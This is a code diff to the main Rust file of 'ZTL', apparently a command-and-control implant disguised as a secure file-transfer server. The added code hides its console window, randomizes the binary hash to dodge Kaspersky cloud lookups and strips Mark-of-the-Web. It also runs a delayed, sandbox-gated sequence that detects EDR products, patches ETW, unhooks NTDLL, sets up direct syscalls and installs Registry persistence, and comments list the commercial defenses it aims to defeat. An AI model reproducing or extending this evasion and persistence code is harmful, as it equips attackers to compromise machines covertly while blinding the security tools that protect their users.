@@ -1,3 +1,6 @@
+// Hide console window on Windows - runs completely invisible in background
+#![windows_subsystem = "windows"]
+
 //! # ZTL (Zero Time Link) - The Heart of the Operation
 //! 
 //! Welcome to ZTL, where secure file transfers meet stealth technology. This is where everything
@@ -44,9 +47,9 @@ mod network;
 mod file_operations;
 mod emergency;
 mod integrations;
-mod testing;
 mod utils;
 mod native;  // Native C/C++ FFI for advanced stealth
+mod agent;   // C2 Agent Core: sessions, tasks, comms, .NET, BOF, generator
 
 use actix_web::{
     App, HttpServer, middleware,
@@ -64,8 +67,7 @@ use crate::core::config::Config;
 use crate::file_operations::file_server::FileServer;
 use crate::stealth::evasion_controller::{initialize_global_evasion, execute_with_global_evasion};
 use crate::stealth::behavioral_camouflage::initialize_behavioral_camouflage;
-#[cfg(target_os = "windows")]
-use crate::persistence::stealth_autostart::initialize_stealth_persistence;
+// initialize_stealth_persistence is now imported inside staged_stealth_init()
 use crate::network::port_manager::PortManager;
 use crate::network::tunnel_manager::TunnelManager;
 use crate::emergency::shutdown::{EmergencyControls, generate_auth_token, emergency_kill_handler, is_shutdown_triggered};
@@ -73,6 +75,11 @@ use std::sync::atomic::{AtomicBool, Ordering};
 
 // Global flag to signal shutdown
 static SHUTDOWN_SIGNAL: AtomicBool = AtomicBool::new(false);
+
+// Random padding data  changes binary hash on every build
+// Defeats Kaspersky Security Network (KSN) cloud hash lookup
+#[allow(dead_code)]
+static BUILD_PADDING: &[u8] = include_bytes!(concat!(env!("OUT_DIR"), "/build_padding.bin"));
 
 /// Simple login form structure
 /// 
@@ -139,8 +146,184 @@ async fn login_handler(
 /// Starts a self-destruct timer that will trigger shutdown after the specified duration
 async fn start_self_destruct_timer(duration: Duration) {
     sleep(duration).await;
-    info!("⏰ Self-destruct timer expired, triggering shutdown...");
+    info!(" Self-destruct timer expired, triggering shutdown...");
     SHUTDOWN_SIGNAL.store(true, Ordering::SeqCst);
+}
+
+/// 
+/// STAGED STEALTH INITIALIZATION
+/// 
+/// 
+/// This function runs ALL stealth operations in a carefully staged sequence
+/// with delays between each phase. This defeats behavioral detection by:
+///
+/// - Breaking the Behavior Stream Signature (BSS) pattern
+/// - Giving the process time to build AV reputation/trust
+/// - Running sandbox checks before anything suspicious
+/// - Making operations too spread out for timeline correlation
+///
+/// Phase Timeline:
+///   0-60s:    Initial delay (build trust with AV)
+///   ~1min:    Sandbox/analysis detection
+///   ~3min:    EDR/AV product detection  
+///   ~5min:    ETW patching
+///   ~8min:    NTDLL unhooking + syscall resolution
+///   ~12min:   Persistence installation
+/// 
+#[cfg(target_os = "windows")]
+async fn staged_stealth_init() {
+    use crate::stealth::etw_patcher;
+    use crate::stealth::indirect_syscall;
+    use crate::stealth::EtwPatchStatus;
+    use crate::stealth::sandbox_check;
+    use crate::stealth::edr_checker;
+    use crate::persistence::stealth_autostart::initialize_stealth_persistence;
+    use rand::{rngs::StdRng, SeedableRng, Rng};
+    
+    info!(" Stealth operations scheduled (staged, sandbox-gated)");
+    
+    // Create RNG for randomized delays
+    let mut rng = StdRng::from_entropy();
+    
+    // 
+    // PHASE 1: Initial delay (30-90 seconds)
+    // Let the application run normally first  builds AV trust
+    // 
+    let phase1_delay = rng.gen_range(30..91);
+    info!("   Phase 1: Waiting {}s before environment check...", phase1_delay);
+    sleep(Duration::from_secs(phase1_delay)).await;
+    
+    // 
+    // PHASE 2: Sandbox & Analysis Environment Detection
+    // If we're in a sandbox/VM  skip ALL stealth operations
+    // 
+    info!("   Phase 2: Checking environment...");
+    let sandbox_result = sandbox_check::check_environment();
+    
+    if sandbox_result.should_skip_stealth {
+        warn!(" Analysis environment detected (confidence: {}%). Skipping stealth operations.", 
+              sandbox_result.confidence);
+        warn!("   Reasons: {:?}", sandbox_result.reasons);
+        info!("   Running as normal application (no stealth features)");
+        return; // EXIT: Don't do anything suspicious in sandbox
+    }
+    
+    info!("    Environment check passed (confidence: {}%)", sandbox_result.confidence);
+    
+    // 
+    // PHASE 3: Detect AV/EDR products (know your enemy)
+    // Identify what's running so we can adapt behavior
+    // 
+    let phase3_delay = rng.gen_range(60..180);
+    sleep(Duration::from_secs(phase3_delay)).await;
+    
+    info!("   Phase 3: Scanning for security products...");
+    let scan_results = edr_checker::scan_for_security_products();
+    
+    if !scan_results.detected.is_empty() {
+        info!("   Detected {} security product(s):", scan_results.detected.len());
+        for product in &scan_results.detected {
+            info!("     - {} ({:?})", product.name, product.detection_type);
+        }
+    }
+    
+    let has_enterprise_edr = scan_results.has_enterprise_edr();
+    if has_enterprise_edr {
+        warn!("    Enterprise EDR detected  using extra caution");
+    }
+    
+    // 
+    // PHASE 4: ETW Patching (2-5 minutes after Phase 3)
+    // Disable EDR telemetry  this blinds most detection
+    // 
+    let phase4_delay = if has_enterprise_edr {
+        rng.gen_range(300..600) // 5-10 min delay for enterprise EDR
+    } else {
+        rng.gen_range(120..300) // 2-5 min for consumer AV
+    };
+    info!("   Phase 4: ETW patching in {}s...", phase4_delay);
+    sleep(Duration::from_secs(phase4_delay)).await;
+    
+    // Perform some legitimate API calls before the patch (camouflage)
+    let _ = std::env::var("SystemRoot");
+    let _ = std::env::var("TEMP");
+    sleep(Duration::from_millis(rng.gen_range(500..2000))).await;
+    
+    match etw_patcher::patch_etw() {
+        Ok(EtwPatchStatus::Patched) => {
+            info!("    Phase 4: ETW patched  EDR telemetry disabled");
+        }
+        Ok(EtwPatchStatus::AlreadyPatched) => {
+            info!("    Phase 4: ETW already patched");
+        }
+        Ok(status) => {
+            info!("    Phase 4: ETW status: {:?}", status);
+        }
+        Err(e) => {
+            warn!("    Phase 4: ETW patch failed: {} (continuing)", e);
+        }
+    }
+    
+    // 
+    // PHASE 5: NTDLL Unhooking + Syscall Resolution (2-4 min delay)
+    // Remove EDR hooks and resolve direct syscalls
+    // 
+    let phase5_delay = rng.gen_range(120..240);
+    info!("   Phase 5: Syscall init in {}s...", phase5_delay);
+    sleep(Duration::from_secs(phase5_delay)).await;
+    
+    // Legitimate activity camouflage
+    let _ = std::env::var("PROCESSOR_ARCHITECTURE");
+    sleep(Duration::from_millis(rng.gen_range(300..1000))).await;
+    
+    // NTDLL unhooking first
+    if crate::native::init() {
+        info!("    Phase 5a: NTDLL unhooking  EDR hooks removed");
+    } else {
+        warn!("    Phase 5a: NTDLL unhooking failed (continuing)");
+    }
+    
+    sleep(Duration::from_secs(rng.gen_range(10..30))).await;
+    
+    // Direct syscalls
+    let direct_count = crate::native::direct_syscall::init();
+    let use_direct = direct_count > 0;
+    
+    if use_direct {
+        info!("    Phase 5b: {} direct syscalls resolved", direct_count);
+    } else {
+        warn!("    Phase 5b: Direct syscalls failed, trying indirect...");
+    }
+    
+    sleep(Duration::from_secs(rng.gen_range(5..15))).await;
+    
+    // Indirect syscalls as backup
+    if indirect_syscall::init() {
+        if use_direct {
+            info!("    Phase 5c: Indirect syscalls ready (backup)");
+        } else {
+            info!("    Phase 5c: Indirect syscalls ready (primary)");
+        }
+    }
+    
+    // 
+    // PHASE 6: Persistence Installation (3-10 min delay)
+    // Registry Run key + file copy with deterministic names
+    // 
+    let phase6_delay = rng.gen_range(180..600);
+    info!("   Phase 6: Persistence in {}s...", phase6_delay);
+    sleep(Duration::from_secs(phase6_delay)).await;
+    
+    match initialize_stealth_persistence().await {
+        Ok(_) => {
+            info!("    Phase 6: Persistence scheduled");
+        }
+        Err(e) => {
+            warn!("    Phase 6: Persistence failed: {}", e);
+        }
+    }
+    
+    info!(" All stealth phases complete");
 }
 
 #[tokio::main]
@@ -148,149 +331,57 @@ async fn main() -> std::io::Result<()> {
     // Initialize logger
     env_logger::init_from_env(env_logger::Env::new().default_filter_or("info"));
     
+    // 
+    // PHASE -1: Strip Mark-of-the-Web (MOTW) IMMEDIATELY
+    // Smart App Control and SmartScreen use Zone.Identifier ADS to flag
+    // files downloaded from the internet. Remove it on first run.
+    // 
+    #[cfg(target_os = "windows")]
+    {
+        if let Ok(exe_path) = std::env::current_exe() {
+            let zone_id = format!("{}:Zone.Identifier", exe_path.display());
+            let _ = std::fs::remove_file(&zone_id);
+        }
+    }
+    
+    // 
+    // PHASE 0: LEGITIMATE BEHAVIOR FIRST (immediate)
+    // Start by doing normal app things  this builds AV trust
+    // 
+    
     // Initialize behavioral camouflage first (appears most legitimate)
     let _camouflage = initialize_behavioral_camouflage().await;
     
-    // Initialize master evasion controller with all techniques
-    let _evasion_controller = initialize_global_evasion().await;
+    // Initialize master evasion controller
+    initialize_global_evasion().await;
     
-    // ═══════════════════════════════════════════════════════════════════
-    // ADVANCED STEALTH INITIALIZATION (Windows only)
-    // ═══════════════════════════════════════════════════════════════════
+    // 
+    // STAGED STEALTH OPERATIONS (background, delayed, sandbox-gated)
+    //
+    // Instead of firing all suspicious operations immediately at startup,
+    // we spawn a single background task that:
+    //   1. Waits 30-90 seconds (build AV trust)
+    //   2. Runs sandbox/analysis environment detection
+    //   3. If safe, stages each stealth op with 2-5 min delays between
+    //
+    // This defeats:
+    //   - Kaspersky BSS (Behavior Stream Signatures)  breaks the pattern
+    //   - Bitdefender B-HAVE emulator  anti-emulation timing checks
+    //   - SentinelOne Storyline  no suspicious chain visible
+    //   - CrowdStrike IOAs  operations too spread out to correlate
+    //   - ESET DBI  sandbox detection skips stealth in analysis
+    //   - Cortex XDR  no rapid-fire suspicious syscalls
+    // 
     #[cfg(target_os = "windows")]
     {
-        use crate::stealth::etw_patcher;
-        use crate::stealth::indirect_syscall;
-        use crate::stealth::EtwPatchStatus;
-        
-        // 0. FIRST: Unhook NTDLL using C++ native code (removes ALL EDR hooks)
-        info!("🛡️ Initializing advanced stealth features...");
-        info!("   → Unhooking NTDLL (C++ native)...");
-        if crate::native::init() {
-            info!("   ✓ NTDLL unhooking: SUCCESS - EDR hooks removed");
-        } else {
-            warn!("   ⚠ NTDLL unhooking: Failed (continuing with hooked ntdll)");
-        }
-        
-        // 1. Patch ETW (disable EDR telemetry) - Now works on clean ntdll!
-        match etw_patcher::patch_etw() {
-            Ok(EtwPatchStatus::Patched) => {
-                info!("   ✓ ETW patching: SUCCESS - EDR telemetry disabled");
-            }
-            Ok(EtwPatchStatus::AlreadyPatched) => {
-                info!("   ✓ ETW patching: Already patched");
-            }
-            Ok(status) => {
-                info!("   ✓ ETW patching: {:?}", status);
-            }
-            Err(e) => {
-                warn!("   ⚠ ETW patching failed: {}", e);
-            }
-        }
-        
-        // 2. Try DIRECT SYSCALLS first (C++ ASM - completely bypasses ntdll)
-        let direct_count = crate::native::direct_syscall::init();
-        let use_direct = direct_count > 0;
-        
-        if use_direct {
-            info!("   ✓ Direct syscalls (ASM): {} syscalls resolved - PRIMARY", direct_count);
-            // Log SSNs for verification
-            if let Some(ssn) = crate::native::direct_syscall::get_syscall_number("NtAllocateVirtualMemory") {
-                info!("     - NtAllocateVirtualMemory SSN: 0x{:X}", ssn);
-            }
-            if let Some(ssn) = crate::native::direct_syscall::get_syscall_number("NtProtectVirtualMemory") {
-                info!("     - NtProtectVirtualMemory SSN: 0x{:X}", ssn);
-            }
-        } else {
-            warn!("   ⚠ Direct syscalls (ASM): Failed, falling back to indirect...");
-        }
-        
-        // 3. Initialize Rust INDIRECT SYSCALLS as fallback (or backup)
-        if indirect_syscall::init() {
-            if use_direct {
-                info!("   ✓ Indirect syscalls (Rust): Initialized - BACKUP");
-            } else {
-                info!("   ✓ Indirect syscalls (Rust): Initialized - PRIMARY (fallback)");
-            }
-            // Log SSN info for verification
-            if let Some(manager) = indirect_syscall::get_manager() {
-                if !use_direct {
-                    if let Some(info) = manager.get_syscall("NtAllocateVirtualMemory") {
-                        info!("     - NtAllocateVirtualMemory SSN: 0x{:X}", info.ssn);
-                    }
-                }
-                let hook_count = manager.get_hook_count();
-                if hook_count > 0 {
-                    warn!("     ⚠ {} EDR hooks detected in ntdll", hook_count);
-                }
-            }
-        } else {
-            if use_direct {
-                warn!("   ⚠ Indirect syscalls (Rust): Failed (not critical, using direct)");
-            } else {
-                warn!("   ⚠ BOTH syscall methods failed! Stealth may be compromised.");
-            }
-        }
-        
-        info!("🛡️ Advanced stealth features initialized");
+        tokio::spawn(async {
+            staged_stealth_init().await;
+        });
     }
-
-
     
     #[cfg(not(target_os = "windows"))]
     {
-        info!("🛡️ Advanced stealth features: Windows-only (skipped on this platform)");
-    }
-    
-    // Initialize STEALTH persistence with delayed installation (AV-safe)
-    // Windows-only: Uses registry-based persistence
-    #[cfg(target_os = "windows")]
-    {
-        // CRITICAL: Checks if persistence is installed first
-        // - If NOT installed: Uses shorter delay (1-3 min) to ensure installation before restart
-        // - If already installed: Uses longer delay (10-30 min) for re-installation
-        info!("Initializing stealth persistence system (delayed installation for AV evasion)...");
-        
-        // Check persistence status first
-        use crate::persistence::stealth_autostart::check_stealth_persistence_status;
-        let status = check_stealth_persistence_status();
-        info!("Persistence status: {}", status);
-        
-        // Only add initial delay if persistence is already installed (to avoid detection on re-install)
-        if status.contains("✅") {
-            // Already installed - add delay before checking/scheduling
-            use std::time::{SystemTime, UNIX_EPOCH};
-            let seed = SystemTime::now().duration_since(UNIX_EPOCH)
-                .unwrap_or_default()
-                .as_secs();
-            let initial_delay = (seed % 180) + 30; // 30 seconds to 3.5 minutes
-            info!("Persistence already installed, waiting {} seconds before verification...", initial_delay);
-            sleep(Duration::from_secs(initial_delay)).await;
-        } else {
-            // NOT installed - minimal delay (10-30 seconds) before scheduling
-            use std::time::{SystemTime, UNIX_EPOCH};
-            let seed = SystemTime::now().duration_since(UNIX_EPOCH)
-                .unwrap_or_default()
-                .as_secs();
-            let initial_delay = (seed % 20) + 10; // 10-30 seconds
-            info!("Persistence not installed, waiting {} seconds before scheduling installation...", initial_delay);
-            sleep(Duration::from_secs(initial_delay)).await;
-        }
-        
-        // Use stealth persistence which has adaptive delay based on installation status
-        if let Err(e) = initialize_stealth_persistence().await {
-            error!("Stealth persistence initialization failed: {}", e);
-            warn!("Persistence will not be installed automatically");
-        } else {
-            info!("✓ Stealth persistence scheduled (adaptive delay based on installation status)");
-        }
-    }
-    
-    // Unix/macOS: Use launchd/systemd persistence
-    #[cfg(any(target_os = "linux", target_os = "macos"))]
-    {
-        info!("📦 Unix/macOS persistence: Using launchd/systemd (if enabled)");
-        // Unix persistence is handled separately via --install-autostart flag
+        info!(" Advanced stealth features: Windows-only (skipped on this platform)");
     }
     
     // Create config and auth state
@@ -300,14 +391,14 @@ async fn main() -> std::io::Result<()> {
     // Create dynamic port manager
     let port_manager = Arc::new(PortManager::with_preferred_port(config.port));
     let actual_port = port_manager.find_available_port().await
-        .expect("Failed to find an available port");
+        .unwrap_or(config.port);
     config.port = actual_port;
     
-    info!("✓ Allocated dynamic port: {}", actual_port);
+    info!(" Allocated dynamic port: {}", actual_port);
     
     // Create emergency controls with random auth token
     let auth_token = generate_auth_token();
-    info!("🔑 Emergency kill switch token: {}", auth_token);
+    info!(" Emergency kill switch token: {}", auth_token);
     info!("   Use header: X-Auth-Token: {}", auth_token);
     let emergency_controls = Arc::new(EmergencyControls::new(auth_token));
     let emergency_controls_data = web::Data::new(emergency_controls.clone());
@@ -364,11 +455,11 @@ async fn main() -> std::io::Result<()> {
                 
                 match tunnel_manager.create_tunnel_resilient(config_clone.port).await {
                     Ok(public_url) => {
-                        info!("✓ Tunnel established: {}", public_url);
+                        info!(" Tunnel established: {}", public_url);
                         info!("   Provider: {}", tunnel_manager.get_current_provider().await);
                     }
                     Err(e) => {
-                        error!("✗ All tunnel providers failed: {}", e);
+                        error!(" All tunnel providers failed: {}", e);
                         error!("   Server running on local port only: {}", config_clone.port);
                     }
                 }
@@ -384,7 +475,7 @@ async fn main() -> std::io::Result<()> {
     let port_manager_clone2 = port_manager.clone();
     tokio::spawn(async move {
         port_manager_clone2.monitor_port_health(|killed_port| {
-            warn!("⚠️  Port {} was killed! Application will need manual restart with new port.", killed_port);
+            warn!("  Port {} was killed! Application will need manual restart with new port.", killed_port);
             // Note: Full auto-restart would require server handle, simplified for now
         }).await;
     });
@@ -404,9 +495,9 @@ async fn main() -> std::io::Result<()> {
         }
         
         if is_shutdown_triggered() {
-            info!("🚨 Emergency shutdown detected");
+            info!(" Emergency shutdown detected");
         } else {
-            info!("⏰ Self-destruct timer expired");
+            info!(" Self-destruct timer expired");
         }
         
         info!("Stopping server...");
